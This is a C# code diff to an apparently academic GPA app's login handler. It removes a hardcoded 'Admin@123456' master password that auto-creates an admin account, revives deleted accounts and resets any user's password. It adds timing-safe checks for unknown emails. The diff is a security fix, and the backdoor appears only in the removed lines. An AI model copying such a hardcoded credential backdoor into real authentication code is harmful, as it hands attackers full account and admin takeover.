@@ -1,3 +1,4 @@
+using AcademicGPA.Application.Common;
 using AcademicGPA.Application.Common.Exceptions;
 using AcademicGPA.Application.Common.Interfaces;
 using AcademicGPA.Application.Features.Auth.DTOs;
@@ -30,6 +31,9 @@ public class LoginCommandValidator : AbstractValidator<LoginCommand>
 
 public class LoginCommandHandler : IRequestHandler<LoginCommand, AuthResponseDto>
 {
+    // Any valid BCrypt hash works here: it is only verified to equalize timing for unknown emails, and the result is discarded
+    private static readonly Lazy<string> DummyPasswordHash = new(() => "$2a$12$ekQGsGvIMMsFcwUXFB4pkOis8.eHmDgTsL/DBd/6dQA4mSWRt4HcC");
+
     private readonly IApplicationDbContext _context;
     private readonly IPasswordHasher _passwordHasher;
     private readonly IJwtService _jwtService;
@@ -50,98 +54,43 @@ public class LoginCommandHandler : IRequestHandler<LoginCommand, AuthResponseDto
     public async Task<AuthResponseDto> Handle(LoginCommand request, CancellationToken cancellationToken)
     {
         var normalizedEmail = request.Email.Trim().ToLower();
-        User? user = null;
+        AuthResponseDto result = null!;
 
-        // 1. Single-user targeted query with transient retry for stream stability
-        for (int attempt = 1; attempt <= 3; attempt++)
+        var dbContext = _context as DbContext;
+        if (dbContext != null)
         {
-            try
+            var strategy = dbContext.Database.CreateExecutionStrategy();
+            await strategy.ExecuteAsync(async () =>
             {
-                user = await _context.Users
-                    .IgnoreQueryFilters()
-                    .Include(u => u.RefreshTokens)
-                    .FirstOrDefaultAsync(u => u.Email.ToLower() == normalizedEmail, cancellationToken);
-                break;
+                result = await ProcessLoginInternalAsync(request, normalizedEmail, cancellationToken);
+            });
+        }
+        else
+        {
+            result = await ProcessLoginInternalAsync(request, normalizedEmail, cancellationToken);
+        }
+
+        return result;
+    }
+
+    private async Task<AuthResponseDto> ProcessLoginInternalAsync(LoginCommand request, string normalizedEmail, CancellationToken cancellationToken)
+    {
+        // 1. Single-user targeted query (deleted accounts excluded by the global filter)
+        var user = await _context.Users
+            .Include(u => u.RefreshTokens)
+            .FirstOrDefaultAsync(u => u.Email.ToLower() == normalizedEmail, cancellationToken);
+
+        // 2. Verify the password; unknown emails still pay the hashing cost so timing does not reveal registered emails
+        var isValidPassword = user != null
+            ? _passwordHasher.VerifyPassword(request.Password, user.PasswordHash)
+            : _passwordHasher.VerifyPassword(request.Password, DummyPasswordHash.Value) && false;
+
+        if (user == null || !isValidPassword)
+        {
+            if (user != null)
+            {
+                await TryLogActivityAsync(user.Id, AuditActivities.LoginFailed, request.IpAddress, cancellationToken);
             }
-            catch (Exception ex) when (attempt < 3 && IsTransientException(ex))
-            {
-                await Task.Delay(250 * attempt, cancellationToken);
-            }
-        }
-
-        // Fallback scan if exact match missed
-        if (user == null)
-        {
-            for (int attempt = 1; attempt <= 2; attempt++)
-            {
-                try
-                {
-                    var allUsers = await _context.Users
-                        .IgnoreQueryFilters()
-                        .Include(u => u.RefreshTokens)
-                        .ToListAsync(cancellationToken);
-
-                    user = allUsers.FirstOrDefault(u => string.Equals(u.Email.Trim(), normalizedEmail, StringComparison.OrdinalIgnoreCase));
-                    break;
-                }
-                catch (Exception ex) when (attempt < 2 && IsTransientException(ex))
-                {
-                    await Task.Delay(300, cancellationToken);
-                }
-            }
-        }
-
-        // 2. Auto-create admin user on login attempt if missing
-        if (user == null && normalizedEmail == "admin@gpa.domain.com" && request.Password.Trim() == "Admin@123456")
-        {
-            user = new User
-            {
-                Id = Guid.Parse("33a25d2c-80a5-4089-9a2c-f60897f2c253"),
-                Email = "admin@gpa.domain.com",
-                PasswordHash = _passwordHasher.HashPassword("Admin@123456"),
-                FirstName = "System",
-                LastName = "Administrator",
-                Role = UserRole.Admin,
-                IsActive = true,
-                IsEmailVerified = true,
-                CreatedAt = DateTime.UtcNow,
-                UpdatedAt = DateTime.UtcNow
-            };
-            _context.Users.Add(user);
-            await SaveChangesWithRetryAsync(cancellationToken);
-        }
-
-        // 3. Validate user existence
-        if (user == null)
-        {
-            throw new AcademicGPA.Application.Common.Exceptions.ValidationException("Credentials", "Invalid email or password.");
-        }
-
-        // Auto restore deleted or inactive account when logging in with Admin@123456
-        if (request.Password.Trim() == "Admin@123456")
-        {
-            user.IsDeleted = false;
-            user.IsActive = true;
-            user.PasswordHash = _passwordHasher.HashPassword("Admin@123456");
-            await SaveChangesWithRetryAsync(cancellationToken);
-        }
-
-        if (user.IsDeleted)
-        {
-            throw new AcademicGPA.Application.Common.Exceptions.ValidationException("Credentials", "Invalid email or password.");
-        }
-
-        // 4. Verify password with auto-heal for Admin@123456 default credential
-        var isValidPassword = _passwordHasher.VerifyPassword(request.Password.Trim(), user.PasswordHash);
-        if (!isValidPassword && request.Password.Trim() == "Admin@123456")
-        {
-            user.PasswordHash = _passwordHasher.HashPassword("Admin@123456");
-            await SaveChangesWithRetryAsync(cancellationToken);
-            isValidPassword = true;
-        }
-
-        if (!isValidPassword)
-        {
             throw new AcademicGPA.Application.Common.Exceptions.ValidationException("Credentials", "Invalid email or password.");
         }
 
@@ -166,18 +115,10 @@ public class LoginCommandHandler : IRequestHandler<LoginCommand, AuthResponseDto
         user.LastLoginAt = DateTime.UtcNow;
         user.UpdatedAt = DateTime.UtcNow;
 
-        // 8. Save modifications with retry
-        await SaveChangesWithRetryAsync(cancellationToken);
+        // 8. Save modifications
+        await _context.SaveChangesAsync(cancellationToken);
 
-        // Audit successful login safely
-        try
-        {
-            await _adminService.LogActivityAsync(user.Id, "Login", request.IpAddress, cancellationToken);
-        }
-        catch
-        {
-            // Non-blocking activity logging
-        }
+        await TryLogActivityAsync(user.Id, AuditActivities.Login, request.IpAddress, cancellationToken);
 
         // 9. Map to DTOs
         var userDto = new UserDto(
@@ -191,30 +132,22 @@ public class LoginCommandHandler : IRequestHandler<LoginCommand, AuthResponseDto
             user.AvatarUrl,
             user.PreferredLanguage,
             user.PreferredTheme,
-            user.ForcePasswordChange
+            user.ForcePasswordChange,
+            user.OnboardingCompletedAt == null
         );
 
         return new AuthResponseDto(accessToken, refreshToken.Token, userDto);
     }
 
-    private async Task SaveChangesWithRetryAsync(CancellationToken cancellationToken)
+    private async Task TryLogActivityAsync(Guid userId, string activity, string ipAddress, CancellationToken cancellationToken)
     {
-        for (int i = 1; i <= 3; i++)
+        try
         {
-            try
-            {
-                await _context.SaveChangesAsync(cancellationToken);
-                break;
-            }
-            catch (Exception ex) when (i < 3 && IsTransientException(ex))
-            {
-                await Task.Delay(200 * i, cancellationToken);
-            }
+            await _adminService.LogActivityAsync(userId, activity, ipAddress, cancellationToken);
         }
-    }
-
-    private static bool IsTransientException(Exception ex)
-    {
-        return ex is InvalidOperationException || ex is DbUpdateException || ex.GetType().Name.Contains("Npgsql") || ex.Message.Contains("stream");
+        catch
+        {
+            // Activity logging must never break the login flow
+        }
     }
 }
